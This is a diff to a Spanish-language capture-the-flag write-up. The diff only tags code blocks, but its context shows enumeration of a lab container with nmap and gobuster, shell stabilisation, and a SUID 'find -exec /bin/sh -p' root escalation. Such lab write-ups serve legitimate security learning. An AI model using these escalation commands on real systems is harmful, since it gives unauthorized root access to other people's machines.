@@ -31,7 +31,7 @@ Sigo enumerando los puertos abiertos con nmap.
 
  
 
-```
+```text
 Nmap scan report for 172.17.0.2
 Host is up (0.0000070s latency).
 Not shown: 65534 closed tcp ports (reset)
@@ -55,7 +55,7 @@ Empiezo haciendo un curl a la web y veo que devuelve que no tenemos permiso para
 
 `curl -s http://172.17.0.2`
 
-```
+```html
 <!DOCTYPE HTML PUBLIC "-//IETF//DTD HTML 2.0//EN">
 <html><head>
 <title>403 Forbidden</title>
@@ -76,7 +76,7 @@ Viendo esto decido seguir con gobuster para enumerar subdirectorios.
 - `-b "403, 404"` excluye de los resultados las respuestas con esos códigos de estado.
 - `-t 20` usa 20 hilos para ir más rápido.
 
-```
+```text
 Gobuster v3.8.2
 by OJ Reeves (@TheColonial) & Christian Mehlmauer (@firefart)
 ===============================================================
@@ -144,7 +144,7 @@ Y conseguimos acceso como `www-data`.
 
 Una vez dentro estabilizamos la shell.
 
-```
+```bash
 script /dev/null -c bash
 # Ctrl+Z
 stty raw -echo; fg
@@ -158,7 +158,7 @@ Una vez dentro empiezo con `sudo -l`
 
 `sudo -l`
 
-```
+```text
 We trust you have received the usual lecture from the local System
 Administrator. It usually boils down to these three things:
 
@@ -173,7 +173,7 @@ Lo descarto, sigo con los binarios SUID.
 
 `find / -perm -4000 -type f 2>/dev/null`
 
-```
+```text
 /usr/bin/passwd
 /usr/bin/chfn
 /usr/bin/find
@@ -194,7 +194,7 @@ Y al consultarlo en GTFOBins veo que permite la escalada de privilegios.
 
 Lo ejecuto.
 
-```
+```bash
 find . -exec /bin/sh -p \; -quit
 ```
 
@@ -204,14 +204,14 @@ find . -exec /bin/sh -p \; -quit
 
 Comprobamos qué permisos tenemos.
 
-```
+```bash
 id
 uid=33(www-data) gid=33(www-data) euid=0(root) groups=33(www-data)
 ```
 
 Y vemos el contenido de la flag en `/root`.
 
-```
+```bash
 cat secretitomaximo.txt
 REDACTED[****]
 ```
